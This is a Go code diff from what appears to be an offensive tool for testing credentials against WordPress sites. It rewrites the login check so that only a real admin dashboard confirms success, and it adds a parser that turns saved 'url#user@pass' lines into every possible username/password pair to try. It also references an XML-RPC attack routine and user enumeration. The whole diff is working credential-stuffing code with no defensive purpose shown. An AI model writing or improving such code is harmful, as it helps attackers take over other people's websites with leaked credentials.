@@ -318,43 +318,41 @@ var (
 )
 
 func WPLogin(ctx context.Context, s *Session, base, user, pass string, timeout time.Duration) bool {
-	resp, err := s.PostForm(ctx, join(base, "/wp-login.php"), map[string]string{
+	if _, err := s.PostForm(ctx, join(base, "/wp-login.php"), map[string]string{
 		"log": user, "pwd": pass, "wp-submit": "Log In", "testcookie": "1",
 		"redirect_to": join(base, "/wp-admin/"),
-	}, nil, timeout)
-	if err != nil {
+	}, nil, timeout); err != nil {
 		return false
 	}
-	body := strings.ToLower(resp.Body)
-	final := strings.ToLower(resp.URL)
+	// Only /wp-admin/ decides. Plenty of installs bounce a failed login to
+	// /wp-admin/ too, and a theme can contain the word "dashboard" in its login
+	// page — both used to report logins that did not exist.
+	return adminSession(ctx, s, base, timeout)
+}
 
-	ok := false
-	if strings.Contains(final, "/wp-admin") && !strings.Contains(final, "wp-login.php") {
-		ok = true
+// adminSession is the strict test: with the cookies the login left behind,
+// /wp-admin/ must answer 200, carry the admin chrome and not be the login form.
+func adminSession(ctx context.Context, s *Session, base string, timeout time.Duration) bool {
+	admin, err := s.Get(ctx, join(base, "/wp-admin/"), timeout)
+	if err != nil || admin == nil {
+		return false
 	}
-	for _, m := range successMarkers {
-		if strings.Contains(body, m) {
-			if !strings.Contains(body, "login_error") && !strings.Contains(body, "incorrect password") {
-				ok = true
-			}
+	b := strings.ToLower(admin.Body)
+	if admin.Status != 200 {
+		return false
+	}
+	if strings.Contains(b, `id="loginform"`) || strings.Contains(b, "user_login") && strings.Contains(b, "user_pass") {
+		return false
+	}
+	for _, marker := range []string{
+		"wpadminbar", "wp-admin-bar", "adminmenu", `id="wpwrap"`,
+		"wp-admin/css", "dashboard", "howdy",
+	} {
+		if strings.Contains(b, marker) {
+			return true
 		}
 	}
-	for _, m := range failureMarkers {
-		if strings.Contains(body, m) && !strings.Contains(body, "wp-admin-bar-logout") && !strings.Contains(body, "id=\"wpadminbar\"") {
-			ok = false
-		}
-	}
-	if !ok {
-		if admin, err := s.Get(ctx, join(base, "/wp-admin/"), timeout); err == nil {
-			ab := strings.ToLower(admin.Body)
-			af := strings.ToLower(admin.URL)
-			if strings.Contains(af, "wp-admin") && !strings.Contains(af, "wp-login.php") &&
-				(strings.Contains(ab, "dashboard") || strings.Contains(ab, "wpadminbar") || strings.Contains(ab, "profile.php")) {
-				ok = true
-			}
-		}
-	}
-	return ok
+	return false
 }
 
 func XMLRPCAttack(ctx context.Context, s *Session, base, user, pass string, timeout time.Duration) bool {
@@ -393,4 +391,64 @@ func enumerateUsers(ctx context.Context, s *Session, base string, timeout time.D
 		return []string{"admin"}
 	}
 	return users
+}
+
+// CredCandidate is one way a stored "url#user@pass" line could be split.
+type CredCandidate struct {
+	User string
+	Pass string
+}
+
+// ParseTargetCandidates returns every plausible (user, password) split of a
+// saved line. Saved creds are ambiguous: an email login contains '@', and a
+// password may contain '@', '#' or ':' too, so a single split silently produces
+// wrong passwords. The caller tries each until the site accepts one.
+func ParseTargetCandidates(raw string) []CredCandidate {
+	t := strings.TrimSpace(reTagPrefix.ReplaceAllString(raw, ""))
+	if t == "" {
+		return nil
+	}
+	var rest string
+	switch {
+	case strings.Contains(t, "#"):
+		if i := strings.Index(t, "#"); i > 0 {
+			rest = t[i+1:]
+		}
+	case strings.Count(t, "|") >= 2:
+		parts := strings.SplitN(t, "|", 3)
+		rest = parts[1] + "@" + parts[2]
+	case strings.Count(t, ":") >= 2:
+		// url:user:pass — drop scheme then take the rest
+		if i := strings.Index(t, "://"); i > 0 {
+			if j := strings.Index(t[i+3:], ":"); j >= 0 {
+				rest = t[i+3+j+1:]
+			}
+		}
+	}
+	if rest == "" {
+		return nil
+	}
+
+	out := []CredCandidate{}
+	seen := map[string]bool{}
+	add := func(u, p string) {
+		if u == "" || seen[u+"\x00"+p] {
+			return
+		}
+		seen[u+"\x00"+p] = true
+		out = append(out, CredCandidate{User: u, Pass: p})
+	}
+	if i := strings.Index(rest, "@"); i > 0 {
+		add(rest[:i], rest[i+1:])
+	}
+	if i := strings.LastIndex(rest, "@"); i > 0 {
+		add(rest[:i], rest[i+1:])
+	}
+	if i := strings.Index(rest, ":"); i > 0 {
+		add(rest[:i], rest[i+1:])
+	}
+	if i := strings.LastIndex(rest, ":"); i > 0 {
+		add(rest[:i], rest[i+1:])
+	}
+	return out
 }
